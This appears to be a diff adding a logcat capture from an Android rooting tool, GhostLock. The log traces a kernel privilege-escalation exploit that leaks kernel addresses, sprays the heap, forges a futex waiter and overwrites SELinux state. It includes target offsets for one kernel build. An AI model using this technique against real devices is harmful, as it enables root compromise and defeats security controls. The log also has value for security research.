@@ -1,0 +1,130 @@
+--------- beginning of main
+10-06 23:40:01.035 I/GhostLock( 2601): boot: android.intent.action.LOCKED_BOOT_COMPLETED locked=true armed=false
+10-06 23:41:45.653 D/ShizukuProvider( 2601): Initialize Sui: false
+10-06 23:42:01.995 D/Shizuku ( 4023): start_server
+10-06 23:42:02.001 D/Shizuku ( 4064): child
+10-06 23:42:02.002 D/Shizuku ( 4064): exec app_process
+10-06 23:42:06.785 D/ShizukuProvider( 2601): Initialize Sui: false
+10-06 23:42:06.942 D/ShizukuProvider( 2601): binder received
+10-06 23:42:06.946 D/ShizukuProvider( 2601): binder received
+10-06 23:42:07.320 D/ShizukuProvider( 4250): Initialize Sui: false
+10-06 23:42:07.326 D/ShizukuProvider( 4250): binder received
+10-06 23:42:07.326 D/ShizukuProvider( 4250): binder received
+10-06 23:42:08.755 D/ShizukuProvider( 4273): Initialize Sui: false
+10-06 23:42:08.817 D/ShizukuProvider( 4273): binder received
+10-06 23:42:08.817 D/ShizukuProvider( 4273): binder received
+10-06 23:42:09.257 D/ShizukuProvider( 4354): Initialize Sui: false
+10-06 23:42:09.265 D/ShizukuProvider( 4354): binder received
+10-06 23:42:09.265 D/ShizukuProvider( 4354): sendBinder is called when already a living binder
+10-06 23:42:10.090 D/ShizukuProvider( 4423): Initialize Sui: false
+10-06 23:42:10.138 D/ShizukuProvider( 4423): binder received
+10-06 23:42:10.138 D/ShizukuProvider( 4423): binder received
+10-06 23:42:16.768 I/GhostLock( 2601): boot: android.intent.action.BOOT_COMPLETED locked=false armed=false
+10-06 23:42:42.890 D/ShizukuProvider( 5018): Initialize Sui: false
+10-06 23:42:42.915 D/ShizukuProvider( 5018): binder received
+10-06 23:42:42.916 D/ShizukuProvider( 5018): binder received
+10-06 23:42:43.319 I/GhostLock( 5018): perm /data/user_de/0/io.github.ghostlock.dace/files/jailbreak/payload.log mode=644
+10-06 23:42:43.326 I/GhostLock( 5018): perm /data/user_de/0/io.github.ghostlock.dace/files/jailbreak/status mode=644
+10-06 23:42:43.333 I/GhostLock( 5018): GL| <s> route=shizuku dry=false
+10-06 23:42:43.407 I/GhostLock( 5018): GL| <s> payload=/data/app/~~jd6Ta82r60pAfV5lXXLO1Q==/io.github.ghostlock.dace-t1oxR9eL66suXg4OOSKXtg==/lib/arm/libghostlock64.so exists=true
+10-06 23:42:43.519 I/GhostLock( 5018): recipe: 18 keys from ghostlock/recipe.env
+10-06 23:42:43.521 I/GhostLock( 5018): GL| <s> recipe keys=21
+10-06 23:42:43.522 I/GhostLock( 5018): GL| <s> shizuku status=READY
+10-06 23:42:43.528 I/GhostLock( 5018): GL| <s> ping=true
+10-06 23:42:43.529 I/GhostLock( 5018): GL| <s> uid=2000
+10-06 23:42:43.530 I/GhostLock( 5018): GL| <s> version=13
+10-06 23:42:43.530 I/GhostLock( 5018): GL| <s> preV11=false
+10-06 23:42:43.531 I/GhostLock( 5018): GL| <s> perm=0
+10-06 23:42:43.532 I/GhostLock( 5018): GL| <s> selinux=u:r:shell:s0
+10-06 23:42:43.532 I/GhostLock( 5018): GL| <s> pkg=13.6.0.r1086.w3000.wear
+10-06 23:42:43.544 I/GhostLock( 5018): GL| <b> binding UserService
+10-06 23:42:47.853 I/GhostLock( 5018): GL| <b> Shizuku UserService connected
+10-06 23:42:47.948 I/GhostLock( 5018): GL| <s> Shizuku ready: uid=2000 Seccomp=0 context=u:r:shell:s0
+10-06 23:42:47.949 I/GhostLock( 5018): GL| <s> workDir=/data/local/tmp
+10-06 23:42:48.004 I/GhostLock( 5018): GL| <s> extracted: from_app.sh glstage.sh magisk.sh magisk_from_app.sh recipe.env
+10-06 23:42:49.419 I/GhostLock( 5018): GL| <s> trim: am kill-all (uid=2000) MemFree 11720 -> 277148 kB
+10-06 23:42:49.502 I/GhostLock( 5018): GL| <b> exec /data/app/~~jd6Ta82r60pAfV5lXXLO1Q==/io.github.ghostlock.dace-t1oxR9eL66suXg4OOSKXtg==/lib/arm/libghostlock64.so
+10-06 23:42:49.630 I/GhostLock( 5018): GL| [*] cpu pair: main=0 consumer=1
+10-06 23:42:49.631 I/GhostLock( 5018): GL| [*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+10-06 23:42:49.633 I/GhostLock( 5018): GL| [*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+10-06 23:42:49.635 I/GhostLock( 5018): GL| [*] [settle] churn metric = vmstat-pages/s
+10-06 23:42:49.636 I/GhostLock( 5018): GL| [*] [settle] waiting for <=80 vmstat-pages/s for 3 consecutive samples (min 3000ms, cap 20000ms, window 5000ms)
+10-06 23:42:54.587 I/GhostLock( 5018): GL| [*] [settle] +5.0s vmstat-pages/s=666 calm<=80 quiet=0/3
+10-06 23:42:59.567 I/GhostLock( 5018): GL| [*] [settle] +10.0s vmstat-pages/s=2733 calm<=80 quiet=0/3
+10-06 23:43:04.553 I/GhostLock( 5018): GL| [*] [settle] +15.0s vmstat-pages/s=1831 calm<=80 quiet=0/3
+10-06 23:43:09.541 I/GhostLock( 5018): GL| [*] [settle] +20.0s vmstat-pages/s=463 calm<=80 quiet=0/3
+10-06 23:43:09.542 I/GhostLock( 5018): GL| [+] [settle] firing: vmstat-pages/s=463 (calm<=80) after 20000ms, 4 samples
+10-06 23:43:09.544 I/GhostLock( 5018): GL| [*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+10-06 23:43:09.546 I/GhostLock( 5018): GL| [*] no external offsets match at /data/local/tmp/offsets.json
+10-06 23:43:09.547 I/GhostLock( 5018): GL| [+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+10-06 23:43:09.547 I/GhostLock( 5018): GL| [*] soc: qcom/other; kernel_phys_load=0x40000000
+10-06 23:43:09.553 I/GhostLock( 5018): GL| [*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+10-06 23:43:09.781 I/GhostLock( 5018): GL| [*] perf task: 0xffffff8047c0c800 (749/1024 votes, 31 candidates near init_task discarded)
+10-06 23:43:09.782 I/GhostLock( 5018): GL| [*] leaked current task_struct 0xffffff8047c0c800 (for the forged waiter)
+10-06 23:43:09.903 I/GhostLock( 5018): GL| [*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+10-06 23:43:09.906 I/GhostLock( 5018): GL| [*] iomem cache: no usable dump, keeping the built-in geometry
+10-06 23:43:09.908 I/GhostLock( 5018): GL| [+] startup context pid=5195 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=235728 attr=u:r:shell:s0 enforce=1
+10-06 23:43:09.909 I/GhostLock( 5018): GL| [+] startup limits pid=5195 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+10-06 23:43:09.911 I/GhostLock( 5018): GL| [+] build config pid=5195 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+10-06 23:43:09.912 I/GhostLock( 5018): GL| [+] p0 profile pid=5195 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+10-06 23:43:10.024 I/GhostLock( 5018): GL| [+] state pid=5195 ce=locked procs=441 memfree=185872 kB memavail=820348 kB swapfree=1280764 kB zone_free=46468 zone_managed=454244 pcp_sum=1050 pcp_max=342 batch=63 high=452 mm_struct=272/17/272 alloc_pages_per_s=40
+10-06 23:43:10.025 I/GhostLock( 5018): GL| [*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+10-06 23:43:10.026 I/GhostLock( 5018): GL| [+] mm slab order=2 source=offsets entry slab=16384 bytes
+10-06 23:43:10.266 I/GhostLock( 5018): GL| [*] perf task: 0xffffff8047c0a400 (891/1024 votes, 6 candidates near init_task discarded)
+10-06 23:43:10.507 I/GhostLock( 5018): GL| [*] perf task: 0xffffff8056003600 (917/1024 votes, 0 candidates near init_task discarded)
+10-06 23:43:10.748 I/GhostLock( 5018): GL| [*] perf task: 0xffffff8047c0ec00 (865/1024 votes, 0 candidates near init_task discarded)
+10-06 23:43:10.989 I/GhostLock( 5018): GL| [*] perf task: 0xffffff804d939200 (876/1024 votes, 0 candidates near init_task discarded)
+10-06 23:43:11.230 I/GhostLock( 5018): GL| [*] perf task: 0xffffff80326a4800 (878/1024 votes, 0 candidates near init_task discarded)
+10-06 23:43:11.471 I/GhostLock( 5018): GL| [*] perf task: 0xffffff8055eaec00 (886/1024 votes, 2 candidates near init_task discarded)
+10-06 23:43:11.473 I/GhostLock( 5018): GL| [*] owner pool: 7 tasks
+10-06 23:43:11.474 I/GhostLock( 5018): GL| [*]   owner[0]=0xffffff8047c0a400
+10-06 23:43:11.475 I/GhostLock( 5018): GL| [*]   owner[1]=0xffffff8056003600
+10-06 23:43:11.476 I/GhostLock( 5018): GL| [*]   owner[2]=0xffffff8047c0ec00
+10-06 23:43:11.477 I/GhostLock( 5018): GL| [*]   owner[3]=0xffffff804d939200
+10-06 23:43:11.479 I/GhostLock( 5018): GL| [*]   owner[4]=0xffffff80326a4800
+10-06 23:43:11.480 I/GhostLock( 5018): GL| [*]   owner[5]=0xffffff8055eaec00
+10-06 23:43:11.481 I/GhostLock( 5018): GL| [*]   owner[6]=0xffffff8047c0c800
+10-06 23:43:11.483 I/GhostLock( 5018): GL| [*] main thread running on cpu=0
+10-06 23:43:11.485 I/GhostLock( 5018): GL| [*] [T+0ms] exploit start
+10-06 23:43:11.486 I/GhostLock( 5018): GL| [-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+10-06 23:43:11.487 I/GhostLock( 5018): GL| [*] [T+3ms] pre-W1 drain
+10-06 23:43:11.489 I/GhostLock( 5018): GL| [*] W1 payload: child-node (stores base+0x100)
+10-06 23:43:11.490 I/GhostLock( 5018): GL| [*] W1: SELinux attempt 1/5
+10-06 23:43:11.594 I/GhostLock( 5018): GL| [*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-06 23:43:11.597 I/GhostLock( 5018): GL| [*] [T+207ms]   heap spray start
+10-06 23:43:11.600 I/GhostLock( 5018): GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-06 23:43:11.714 I/GhostLock( 5018): GL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-06 23:43:12.078 I/GhostLock( 5018): GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +398ms
+10-06 23:43:12.560 I/GhostLock( 5018): GL| [*] [spray] finding futex collisions... +909ms
+10-06 23:43:13.407 I/GhostLock( 5018): GL| [*] [spray] early collision screen 16/7 at 31%
+10-06 23:43:14.010 I/GhostLock( 5018): GL| [*] [spray] futex collisions found +2421ms
+10-06 23:43:14.136 I/GhostLock( 5018): GL| [*] [spray] mm_struct leaked=0xffffff805aae5800 +2480ms
+10-06 23:43:14.138 I/GhostLock( 5018): GL| [*] [spray] leaked=ffffff805aae5800 slab_base=ffffff805aae4000 frag_order=2
+10-06 23:43:14.139 I/GhostLock( 5018): GL| [*] payload waiter@ffffff805aae5180 compact=1 child=1 value=ffffff805aae4100 target=ffffff8002d240f8
+10-06 23:43:14.140 I/GhostLock( 5018): GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-06 23:43:14.141 I/GhostLock( 5018): GL| [*]   pi_tree    = {pc=ffffff805aae4100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+10-06 23:43:14.143 I/GhostLock( 5018): GL| [*]   store bytes: 00 41 ae (enforcing/checkreqprot/initialized)
+10-06 23:43:14.146 I/GhostLock( 5018): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 23:43:14.260 I/GhostLock( 5018): GL| [*] [churn] 25591 vmstat-pages/s memfree=89480 kB memavail=739636 kB
+10-06 23:43:14.261 I/GhostLock( 5018): GL| [*] [slab] whole prepare: mm 848->816 (-32) slabs 53->51 (-2)
+10-06 23:43:14.262 I/GhostLock( 5018): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=5190
+10-06 23:43:14.263 I/GhostLock( 5018): GL| [*] [spray] payload ready +2643ms
+10-06 23:43:14.497 I/GhostLock( 5018): GL| [-] page ffffff805aae4000 stores byte ae over selinux_state.initialized (bit0=0 -> every SID lookup fails); taking another
+10-06 23:43:14.498 I/GhostLock( 5018): GL| [-] prepare_kernel_page retry 1/12 +2869ms
+10-06 23:43:14.499 I/GhostLock( 5018): GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-06 23:43:14.500 I/GhostLock( 5018): GL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-06 23:43:15.220 I/GhostLock( 5018): GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +679ms
+10-06 23:43:15.942 I/GhostLock( 5018): GL| [*] [spray] finding futex collisions... +1378ms
+10-06 23:43:16.665 I/GhostLock( 5018): GL| [*] [spray] early collision screen 16/7 at 31%
+10-06 23:43:17.390 I/GhostLock( 5018): GL| [*] [spray] futex collisions found +2875ms
+10-06 23:43:17.511 I/GhostLock( 5018): GL| [*] [spray] mm_struct leaked=0xffffff8037b9f800 +2955ms
+10-06 23:43:17.512 I/GhostLock( 5018): GL| [*] [spray] leaked=ffffff8037b9f800 slab_base=ffffff8037b9c000 frag_order=2
+10-06 23:43:17.513 I/GhostLock( 5018): GL| [*] payload waiter@ffffff8037b9d180 compact=1 child=1 value=ffffff8037b9c100 target=ffffff8002d240f8
+10-06 23:43:17.514 I/GhostLock( 5018): GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-06 23:43:17.515 I/GhostLock( 5018): GL| [*]   pi_tree    = {pc=ffffff8037b9c100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+10-06 23:43:17.516 I/GhostLock( 5018): GL| [*]   store bytes: 00 c1 b9 (enforcing/checkreqprot/initialized)
+10-06 23:43:17.517 I/GhostLock( 5018): GL| [*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+10-06 23:43:17.632 I/GhostLock( 5018): GL| [*] [churn] 1793 vmstat-pages/s memfree=128276 kB memavail=758832 kB
+10-06 23:43:17.633 I/GhostLock( 5018): GL| [*] [slab] whole prepare: mm 848->816 (-32) slabs 53->51 (-2)
+10-06 23:43:17.634 I/GhostLock( 5018): GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=512 mov_us=4272
+10-06 23:43:17.635 I/GhostLock( 5018): GL| [*] [spray] payload ready +3114ms
